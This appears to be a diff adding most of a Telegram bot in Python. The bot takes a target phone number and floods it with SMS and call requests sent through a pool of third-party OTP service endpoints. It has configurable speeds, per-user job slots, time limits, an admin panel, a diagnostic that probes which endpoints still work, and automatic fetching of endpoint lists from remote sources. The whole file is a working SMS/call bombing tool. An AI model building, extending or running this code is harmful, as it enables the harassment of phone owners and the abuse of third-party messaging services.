+        txt = R(T["stopped"], sent=job.sent, hit=job.hit, ok=job.ok, bad=job.bad,
+                err=job.err, elapsed=fmt_sec(now - job.started))
+    else:
+        txt = R(T["timeup"], sent=job.sent, hit=job.hit, ok=job.ok, bad=job.bad,
+                err=job.err, elapsed=fmt_sec(now - job.started))
+    await edit_msg(job.chat_id, job.msg_id, txt, None)
+    finish_job(job)
+
+
+def finish_job(job: Job):
+    try:
+        if job.alive_keys:
+            save_alive()
+    except Exception:
+        pass
+    JOBS.pop(job.jid, None)
+    lst = USER_JOBS.get(job.uid)
+    if lst and job.jid in lst:
+        lst.remove(job.jid)
+        if not lst:
+            USER_JOBS.pop(job.uid, None)
+
+
+# ──────────────────────────────  KEYBOARDS  ─────────────────────────
+
+def kb_main(uid):
+    rows = [
+        [InlineKeyboardButton(text=T["btn_sms"], callback_data="m:sms"),
+         InlineKeyboardButton(text=T["btn_call"], callback_data="m:call")],
+        [InlineKeyboardButton(text=T["btn_stats"], callback_data="stats"),
+         InlineKeyboardButton(text=T["btn_plan"], callback_data="plan")],
+        [InlineKeyboardButton(text=T["btn_guide"], callback_data="guide"),
+         InlineKeyboardButton(text=T["btn_diag"], callback_data="diagmenu")],
+    ]
+    if uid in ADMINS:
+        rows.append([InlineKeyboardButton(text=T["btn_admin"], callback_data="adm")])
+    return InlineKeyboardMarkup(inline_keyboard=rows)
+
+
+def kb_back():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text=T["back"], callback_data="menu")]
+    ])
+
+
+def kb_target(uid):
+    d = DRAFT.get(uid, {})
+    sp = d.get("speed", CFG.get("default_speed", "NORMAL"))
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text=T["btn_start"], callback_data="go")],
+        [InlineKeyboardButton(text=f"{T['btn_speed']} · {sp}", callback_data="spmenu")],
+        [InlineKeyboardButton(text=T["back"], callback_data="menu")],
+    ])
+
+
+def kb_speed():
+    rows = []
+    for name, rate in SPEEDS:
+        rows.append([InlineKeyboardButton(text=f"{name} · {rate}/s", callback_data=f"sp:{name}")])
+    rows.append([InlineKeyboardButton(text=T["back"], callback_data="draft")])
+    return InlineKeyboardMarkup(inline_keyboard=rows)
+
+
+def kb_admin():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text=T["btn_on"], callback_data="adm:on"),
+         InlineKeyboardButton(text=T["btn_off"], callback_data="adm:off")],
+        [InlineKeyboardButton(text=T["btn_ulimit"], callback_data="adm:edit:limit_user"),
+         InlineKeyboardButton(text=T["btn_uslots"], callback_data="adm:edit:slots_user")],
+        [InlineKeyboardButton(text=T["btn_alimit"], callback_data="adm:edit:limit_admin"),
+         InlineKeyboardButton(text=T["btn_aslots"], callback_data="adm:edit:slots_admin")],
+        [InlineKeyboardButton(text=T["btn_speeds"], callback_data="adm:speeds"),
+         InlineKeyboardButton(text=T["btn_dspeed"], callback_data="adm:dspeed")],
+        [InlineKeyboardButton(text=T["btn_reload"], callback_data="adm:reload")],
+        [InlineKeyboardButton(text=T["back"], callback_data="menu")],
+    ])
+
+
+def kb_admin_speeds():
+    rows = []
+    for name, rate in SPEEDS:
+        rows.append([InlineKeyboardButton(text=f"{name} · {rate}/s",
+                                          callback_data=f"adm:sp:{name}")])
+    rows.append([InlineKeyboardButton(text=T["btn_adm_back"], callback_data="adm")])
+    return InlineKeyboardMarkup(inline_keyboard=rows)
+
+
+def kb_admin_dspeed():
+    rows = []
+    for name, rate in SPEEDS:
+        mark = "✅ " if name == CFG.get("default_speed") else ""
+        rows.append([InlineKeyboardButton(text=f"{mark}{name} · {rate}/s",
+                                          callback_data=f"adm:dsp:{name}")])
+    rows.append([InlineKeyboardButton(text=T["btn_adm_back"], callback_data="adm")])
+    return InlineKeyboardMarkup(inline_keyboard=rows)
+
+
+def kb_adm_prompt():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [InlineKeyboardButton(text=T["btn_cancel"], callback_data="adm:cancel")]
+    ])
+
+
+# ──────────────────────────────  STATE  ─────────────────────────────
+
+PENDING = {}   # uid -> "sms" | "call"
+DRAFT = {}     # uid -> {"mode", "phone", "speed"}
+ADMIN_EDIT = {}  # uid -> edit key (admin input ka intezaar)
+BOT = None
+
+
+def slot_limit(uid: int) -> int:
+    return int(CFG["slots_admin"] if uid in ADMINS else CFG["slots_user"])
+
+
+def time_limit(uid: int) -> int:
+    return int(CFG["limit_admin"] if uid in ADMINS else CFG["limit_user"])
+
+
+def running_of(uid: int) -> int:
+    return len(USER_JOBS.get(uid, []))
+
+
+def parse_phone(text: str):
+    d = re.sub(r"\D", "", text or "")
+    if 10 <= len(d) <= 12:
+        return d
+    return None
+
+
+def start_text():
+    return R(T["start"], sms=len(SERVICES["sms"]), call=len(SERVICES["call"]),
+             status="on" if GLOBAL_ON else "off")
+
+
+def stats_text(uid):
+    return R(T["stats"], sms=len(SERVICES["sms"]), call=len(SERVICES["call"]),
+             alive=len(ALIVE), running=running_of(uid),
+             status="on" if GLOBAL_ON else "off")
+
+
+def plan_text(uid):
+    role = "ᴀᴅᴍɪɴ" if uid in ADMINS else "ᴜsᴇʀ"
+    return R(T["plan"], role=role, limit=fmt_sec(time_limit(uid)),
+             slots=slot_limit(uid), running=running_of(uid))
+
+
+def admin_text(uid):
+    return R(T["admin_panel"], status="on" if GLOBAL_ON else "off",
+             sms=len(SERVICES["sms"]), call=len(SERVICES["call"]),
+             alive=len(ALIVE), running=running_of(uid),
+             ulimit=fmt_sec(CFG["limit_user"]), uslots=CFG["slots_user"],
+             alimit=fmt_sec(CFG["limit_admin"]), aslots=CFG["slots_admin"],
+             dspeed=CFG.get("default_speed", "NORMAL"))
+
+
+# ──────────────────────────────  HANDLERS  ──────────────────────────
+
+dp = Dispatcher()
+
+
+@dp.message(CommandStart())
+async def h_start(m: Message):
+    uid = m.from_user.id
+    PENDING.pop(uid, None)
+    DRAFT.pop(uid, None)
+    ADMIN_EDIT.pop(uid, None)
+    await m.answer(start_text(), reply_markup=kb_main(uid), parse_mode="HTML",
+                   disable_web_page_preview=True)
+
+
+@dp.message(Command("help"))
+async def h_help(m: Message):
+    await m.answer(R(T["help_msg"]), parse_mode="HTML")
+
+
+@dp.message(Command("id"))
+async def h_id(m: Message):
+    await m.answer(R(T["id_msg"], uid=m.from_user.id), parse_mode="HTML")
+
+
+@dp.message(Command("plan"))
+async def h_plan(m: Message):
+    await m.answer(plan_text(m.from_user.id), parse_mode="HTML")
+
+
+@dp.message(Command("admin"))
+async def h_admin(m: Message):
+    uid = m.from_user.id
+    if uid not in ADMINS:
+        await m.answer(R(T["unknown"]), parse_mode="HTML")
+        return
+    await m.answer(admin_text(uid), reply_markup=kb_admin(), parse_mode="HTML")
+
+
+@dp.message(Command("cancel"))
+async def h_cancel(m: Message):
+    uid = m.from_user.id
+    if ADMIN_EDIT.pop(uid, None):
+        await m.answer(R(T["adm_cancelled"]), parse_mode="HTML")
+    else:
+        await m.answer(R(T["unknown"]), parse_mode="HTML")
+
+
+@dp.message(Command("stop"))
+async def h_stop(m: Message):
+    uid = m.from_user.id
+    jids = list(USER_JOBS.get(uid, []))
+    if not jids:
+        await m.answer(R(T["nothing_running"]), parse_mode="HTML")
+        return
+    for jid in jids:
+        j = JOBS.get(jid)
+        if j:
+            j.stop = True
+    await m.answer(R(T["stopped_ok"]), parse_mode="HTML")
+
+
+@dp.message(Command("diag"))
+async def h_diag(m: Message):
+    parts = (m.text or "").split()
+    phone = parts[1] if len(parts) > 1 else "9876543210"
+    ph = phone_ctx(phone)
+
+    sms_list = list(SERVICES["sms"])
+    call_list = list(SERVICES["call"])
+    total = len(sms_list) + len(call_list)
+    if not total:
+        await m.answer(R(T["no_pool"]), parse_mode="HTML")
+        return
+
+    msg = await m.answer(R(T["diag_running"], n=total), parse_mode="HTML")
+    t0 = time.time()
+    session = aiohttp.ClientSession(connector=aiohttp.TCPConnector(limit=40))
+    sem = asyncio.Semaphore(60)
+
+    async def check(ep):
+        async with sem:
+            try:
+                st, body = await fire(session, ep, ph)
+            except Exception:
+                return False
+            hit, alive = judge(st, body, ep["ind"])
+            return alive
+
+    async def run_all(lst):
+        res = await asyncio.gather(*[check(e) for e in lst])
+        n = 0
+        for e, ok in zip(lst, res):
+            if ok:
+                n += 1
+                ALIVE.add(e["key"])
+        return n
+
+    try:
+        sms_alive, call_alive = await asyncio.gather(run_all(sms_list), run_all(call_list))
+    finally:
+        await session.close()
+
+    save_alive()
+    load_order = ALIVE
+    txt = R(T["diag_done"], sms_alive=sms_alive, sms_all=len(sms_list),
+            call_alive=call_alive, call_all=len(call_list),
+            sec=int(time.time() - t0))
+    try:
+        await msg.edit_text(txt, parse_mode="HTML")
+    except Exception:
+        await m.answer(txt, parse_mode="HTML")
+
+
+async def admin_apply_input(m: Message, key: str):
+    global SPEEDS, RATE
+    uid = m.from_user.id
+    txt = (m.text or "").strip()
+    label, cur, howto = adm_field_info(key)
+    ok = False
+    val = ""
+    if key in ("limit_user", "limit_admin"):
+        sec = parse_duration(txt)
+        if sec and 10 <= sec <= 30 * 86400:
+            CFG[key] = int(sec)
+            val = fmt_sec(sec)
+            ok = True
+    elif key in ("slots_user", "slots_admin"):
+        if txt.isdigit() and 1 <= int(txt) <= 50:
+            CFG[key] = int(txt)
+            val = str(int(txt))
+            ok = True
+    elif key.startswith("speed:"):
+        name = key.split(":", 1)[1]
+        if name in RATE and txt.isdigit() and 1 <= int(txt) <= 5000:
+            for i, (n, _) in enumerate(CFG["speeds"]):
+                if n == name:
+                    CFG["speeds"][i][1] = int(txt)
+            SPEEDS = [(n, int(r)) for n, r in CFG["speeds"]]
+            RATE = dict(SPEEDS)
+            val = f"{txt}/s"
+            ok = True
+    if not ok:
+        await m.answer(R(T["adm_bad_input"], howto=howto), parse_mode="HTML")
+        return
+    save_cfg()
+    ADMIN_EDIT.pop(uid, None)
+    await m.answer(R(T["adm_saved"], label=label, val=val), parse_mode="HTML")
+    await m.answer(admin_text(uid), reply_markup=kb_admin(), parse_mode="HTML")
+
+
+@dp.callback_query()
+async def h_cb(cb: CallbackQuery):
+    uid = cb.from_user.id
+    data = cb.data or ""
+    msg = cb.message
+    try:
+        await cb.answer()
+    except Exception:
+        pass
+    if not msg:
+        return
+
+    async def show(text, kb=None):
+        await edit_msg(msg.chat.id, msg.message_id, text, kb)
+
+    if not (data.startswith("adm:edit:") or data.startswith("adm:sp:")):
+        ADMIN_EDIT.pop(uid, None)
+
+    if data == "menu":
+        PENDING.pop(uid, None)
+        await show(start_text(), kb_main(uid))
+        return
+
+    if data in ("m:sms", "m:call"):
+        PENDING[uid] = data.split(":", 1)[1]
+        await show(R(T["ask_number"]), kb_back())
+        return
+
+    if data == "stats":
+        await show(stats_text(uid), kb_back())
+        return
+
+    if data == "guide":
+        await show(R(T["guide"]), kb_back())
+        return
+
+    if data == "plan":
+        await show(plan_text(uid), kb_back())
+        return
+
+    if data == "diagmenu":
+        await show(R(T["diag_prompt"]), kb_back())
+        return
+
+    if data == "draft":
+        if uid not in DRAFT:
+            await show(start_text(), kb_main(uid))
+            return
+        await show(draft_text(uid), kb_target(uid))
+        return
+
+    if data == "spmenu":
+        if uid not in DRAFT:
+            await show(start_text(), kb_main(uid))
+            return
+        await show(R(T["speed_menu"]), kb_speed())
+        return
+
+    if data.startswith("sp:"):
+        name = data.split(":", 1)[1]
+        if name not in RATE:
+            return
+        if uid not in DRAFT:
+            await show(start_text(), kb_main(uid))
+            return
+        DRAFT[uid]["speed"] = name
+        await show(draft_text(uid), kb_target(uid))
+        return
+
+    if data == "go":
+        await do_start(cb, msg)
+        return
+
+    if data.startswith("stop:"):
+        try:
+            jid = int(data.split(":", 1)[1])
+        except Exception:
+            return
+        j = JOBS.get(jid)
+        if j and j.uid == uid or (j and uid in ADMINS):
+            j.stop = True
+            await show(R(T["stopped_ok"]), None)
+        return
+
+    if data.startswith("adm:edit:") and uid in ADMINS:
+        key = data.split(":", 2)[2]
+        label, cur, howto = adm_field_info(key)
+        if not label:
+            return
+        ADMIN_EDIT[uid] = key
+        await show(R(T["adm_edit_prompt"], label=label, cur=cur, howto=howto),
+                   kb_adm_prompt())
+        return
+
+    if data == "adm:speeds" and uid in ADMINS:
+        await show(R(T["adm_speed_menu"]), kb_admin_speeds())
+        return
+
+    if data == "adm:dspeed" and uid in ADMINS:
+        await show(R(T["adm_dspeed_menu"]), kb_admin_dspeed())
+        return
+
+    if data.startswith("adm:sp:") and uid in ADMINS:
+        name = data.split(":", 2)[2]
+        if name not in RATE:
+            return
+        ADMIN_EDIT[uid] = f"speed:{name}"
+        label, cur, howto = adm_field_info(f"speed:{name}")
+        await show(R(T["adm_edit_prompt"], label=label, cur=cur, howto=howto),
+                   kb_adm_prompt())
+        return
+
+    if data.startswith("adm:dsp:") and uid in ADMINS:
+        name = data.split(":", 2)[2]
+        if name not in RATE:
+            return
+        CFG["default_speed"] = name
+        save_cfg()
+        await show(admin_text(uid), kb_admin())
+        return
+
+    if data == "adm:cancel" and uid in ADMINS:
+        ADMIN_EDIT.pop(uid, None)
+        await show(admin_text(uid), kb_admin())
+        return
+
+    if data == "adm" and uid in ADMINS:
+        await show(admin_text(uid), kb_admin())
+        return
+
+    if data == "adm:on" and uid in ADMINS:
+        global GLOBAL_ON
+        GLOBAL_ON = True
+        await show(admin_text(uid), kb_admin())
+        return
+
+    if data == "adm:off" and uid in ADMINS:
+        GLOBAL_ON = False
+        await show(admin_text(uid), kb_admin())
+        return
+
+    if data == "adm:reload" and uid in ADMINS:
+        await show("<i>reloading…</i>", None)
+        await load_all()
+        await show(R(T["reloaded"], sms=len(SERVICES["sms"]), call=len(SERVICES["call"])),
+                   kb_admin())
+        return
+
+
+def draft_text(uid: int) -> str:
+    d = DRAFT[uid]
+    return R(T["target"], phone=d["phone"],
+             mode="💬 sᴍs" if d["mode"] == "sms" else "📞 call",
+             speed=d["speed"], rate=RATE.get(d["speed"], 15),
+             limit=fmt_sec(time_limit(uid)))
+
+
+async def do_start(cb: CallbackQuery, msg):
+    uid = cb.from_user.id
+    d = DRAFT.get(uid)
+    if not d:
+        await edit_msg(msg.chat.id, msg.message_id, start_text(), kb_main(uid))
+        return
+    if not GLOBAL_ON:
+        await edit_msg(msg.chat.id, msg.message_id, R(T["global_off"]), None)
+        return
+    if running_of(uid) >= slot_limit(uid):
+        await edit_msg(msg.chat.id, msg.message_id,
+                       R(T["slot_full"], slots=slot_limit(uid)), kb_main(uid))
+        return
+
+    job = Job(new_jid(), uid, msg.chat.id, d["phone"], d["mode"],
+              d["speed"], time_limit(uid))
+    JOBS[job.jid] = job
+    USER_JOBS.setdefault(uid, []).append(job.jid)
+    DRAFT.pop(uid, None)
+    await edit_msg(msg.chat.id, msg.message_id, "<i>starting…</i>", None)
+    asyncio.create_task(run_job(BOT, job))
+
+
+@dp.message(F.text)
+async def h_text(m: Message):
+    uid = m.from_user.id
+    if uid in ADMIN_EDIT:
+        if uid in ADMINS:
+            await admin_apply_input(m, ADMIN_EDIT[uid])
+        else:
+            ADMIN_EDIT.pop(uid, None)
+        return
+    mode = PENDING.get(uid)
+    if not mode:
+        await m.answer(R(T["unknown"]), reply_markup=kb_main(uid), parse_mode="HTML")
+        return
+    phone = parse_phone(m.text or "")
+    if not phone:
+        await m.answer(R(T["bad_number"]), parse_mode="HTML")
+        return
+    if running_of(uid) >= slot_limit(uid):
+        await m.answer(R(T["slot_full"], slots=slot_limit(uid)), parse_mode="HTML")
+        return
+    old_speed = DRAFT.get(uid, {}).get("speed", CFG.get("default_speed", "NORMAL"))
+    DRAFT[uid] = {"mode": mode, "phone": phone, "speed": old_speed}
+    PENDING.pop(uid, None)
+    await m.answer(draft_text(uid), reply_markup=kb_target(uid), parse_mode="HTML",
+                   disable_web_page_preview=True)
+
+
+# ──────────────────────────────  BOOT  ──────────────────────────────
+
+async def load_all():
+    load_services()
+    if not SERVICES["sms"] and not SERVICES["call"]:
+        # last resort: try to fetch public lists
+        try:
+            await fetch_remote()
+            load_services()
+        except Exception as ex:
+            print("[boot fetch]", ex)
+
+
+async def _run():
+    global BOT
+    token = read_token()
+    if not token:
+        print("[!] token.txt me bot token daalo")
+        return
+    BOT = Bot(token=token)
+
+    load_alive()
+    await load_all()
+
+    # remote refresh in background
+    async def refresher():
+        while True:
+            try:
+                if (not REMOTE_FILE.exists() or
+                        time.time() - REMOTE_FILE.stat().st_mtime > REMOTE_TTL):
+                    n = await fetch_remote()
+                    if n:
+                        load_services()
+            except Exception as ex:
+                print("[refresh]", ex)
+            await asyncio.sleep(3600)
+
+    asyncio.create_task(refresher())
+
+    try:
+        await dp.start_polling(BOT)
+    finally:
+        pass
+
+
+def main():
+    asyncio.run(_run())
+
+
+if __name__ == "__main__":
+    while True:
+        try:
+            main()
+            time.sleep(3)
+        except KeyboardInterrupt:
+            break
+        except Exception as ex:
+            print("[crash]", repr(ex))
+            time.sleep(5)
